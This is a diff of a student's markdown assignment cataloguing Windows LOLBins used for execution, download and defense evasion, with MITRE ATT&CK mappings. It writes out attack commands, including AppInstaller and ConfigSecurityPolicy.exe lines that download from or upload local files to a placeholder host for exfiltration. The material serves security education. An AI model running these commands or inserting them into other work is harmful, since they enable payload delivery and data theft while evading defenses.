@@ -194,6 +194,7 @@ From the threat reports, select 6 LOLBins that are used for execution, download,
    4. Explain why this technique evades detection
    5. Map it to a MITRE ATT&CK technique
 
+## 🌹Execution, Download, or Defense Evasion LOLBins🌹
 ### 1: 🌻`Atbroker.exe`🌻
 * The exact command you ran:
    *  `ATBroker.exe /start malware`
@@ -223,31 +224,36 @@ From the threat reports, select 6 LOLBins that are used for execution, download,
 * [source](https://lolbas-project.github.io/lolbas/Binaries/Change/)
 
 ### 3: 🌻`AppInstaller.exe`🌻
-1. The exact command you ran:
+* The exact command you ran:
    *  `start ms-appinstaller://?source=https://www.example.org/file.exe`
-2. a screenshot of YOUR output:
+* a screenshot of YOUR output:
 
 
 ***
 
-3. An explanation paragraph describing what the output reveals to an attacker (reference specific fields from your output):
+* An explanation paragraph describing what the output reveals to an attacker (reference specific fields from your output):
    * Allows attackers to bypass built-in browser warnings and security filters like Microsoft Defender SmartScreen when tricking users into installing malicious software.
-4. The MITRE ATT&CK technique ID:
+* The MITRE ATT&CK technique ID:
     * Ingress Tool Transfer: **T1105**
 * [Source](https://lolbas-project.github.io/lolbas/Binaries/AppInstaller/)
 
-### 4: 🌻``🌻
-1. The exact command you ran:
-   *  ``
-2. a screenshot of YOUR output:
+### 4: 🌻`ConfigSecurityPolicy.exe`🌻
+* The exact command you ran:
+ * Upload:
+   *  `ConfigSecurityPolicy.exe C:\Windows\Temp\file.ext https://www.example.org/file.ext`
+ * Download
+   *  `ConfigSecurityPolicy.exe https://www.example.org/file.ext`
+
+* a screenshot of YOUR output:
 
 
 ***
 
-3. An explanation paragraph describing what the output reveals to an attacker (reference specific fields from your output):
-   * 
-4. The MITRE ATT&CK technique ID:
-    * : ** **
+* An explanation paragraph describing what the output reveals to an attacker (reference specific fields from your output):
+   * Attackers can use `ConfigSecurityPolicy` to download malicious payloads or upload data without triggering security alarms.
+* The MITRE ATT&CK technique ID:
+    * Exfiltration Over Web Service: **T1567**
+* 
 
 ### 5: 🌻``🌻
 1. The exact command you ran:
